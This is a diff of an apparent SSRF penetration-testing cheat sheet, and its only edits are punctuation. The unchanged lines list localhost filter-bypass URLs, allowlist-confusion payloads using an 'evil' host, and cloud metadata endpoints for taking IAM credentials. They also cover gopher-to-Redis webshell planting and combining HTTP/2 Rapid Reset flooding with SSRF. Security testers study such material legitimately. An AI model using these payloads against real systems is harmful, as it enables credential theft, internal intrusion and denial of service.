@@ -17,7 +17,7 @@ url=http://<OOB-id>.oast.site   # then watch for the server-sourced hit
 ```
 Compare internal vs external: `http://127.0.0.1:<port>` / `http://localhost` responses vs a dead port (differential = internal reachability).
 
-## Decide — filter bypass
+## Decide - filter bypass
 - Blocklist of `127.0.0.1`/`localhost` → `http://127.1`, `http://0`, `http://[::1]`, `http://2130706433` (decimal), `http://0x7f000001`, `http://127.0.0.1.nip.io`.
 - Allowlist/parser confusion → `http://allowed@evil`, `http://evil#allowed`, `http://allowed.evil.com`, CR/LF + `@`, or a redirect you control (302 → internal).
 - Scheme filter → `gopher://` (raw TCP → Redis/SMTP/internal HTTP), `file://`, `dict://`.
@@ -26,7 +26,7 @@ Compare internal vs external: `http://127.0.0.1:<port>` / `http://localhost` res
 ```bash
 # cloud metadata (the classic high-impact proof):
 http://169.254.169.254/latest/meta-data/iam/security-credentials/      # AWS IMDSv1
-# IMDSv2 needs a PUT token first (SSRF must allow method/headers) — else pivot to a v1 target
+# IMDSv2 needs a PUT token first (SSRF must allow method/headers) - else pivot to a v1 target
 http://metadata.google.internal/computeMetadata/v1/  (Header Metadata-Flavor: Google)  # GCP
 http://169.254.169.254/metadata/instance?api-version=2021-02-01  (Header Metadata:true)  # Azure
 # internal services: gopher:// to Redis (SLAVEOF/CONFIG SET dir → webshell), unauth admin panels, port-scan via response/timing
@@ -55,7 +55,7 @@ http://169.254.169.254/metadata/instance?api-version=2021-02-01  (Header Metadat
 - **GraphQL / Apollo Federation**: `_service` / `_entities` introspection → fetch internal services via `@provides` / `@external` directive abuse.
 - **Webhooks / callbacks**: GitHub/GitLab/Jenkins/Slack webhook config → SSRF via `http://internal:port`. Test webhook delivery to internal hosts.
 - **SAML / OIDC / OAuth `redirect_uri`**: Open redirect chain → SSRF via `redirect_uri=http://169.254.169.254/...` (if validation only checks domain prefix).
-- **HTTP/2 Rapid Reset + SSRF**: `CVE-2023-44487` — flood server with RST_STREAM to cause resource exhaustion; combine with SSRF for amplification.
+- **HTTP/2 Rapid Reset + SSRF**: `CVE-2023-44487` - flood server with RST_STREAM to cause resource exhaustion; combine with SSRF for amplification.
 
 ### Bypass techniques
 - **DNS rebinding**: `rbndr.us` / `nip.io` / `sslip.io` / custom DNS → `http://127.0.0.1.nip.io` resolves to 127.0.0.1 but passes allowlist.
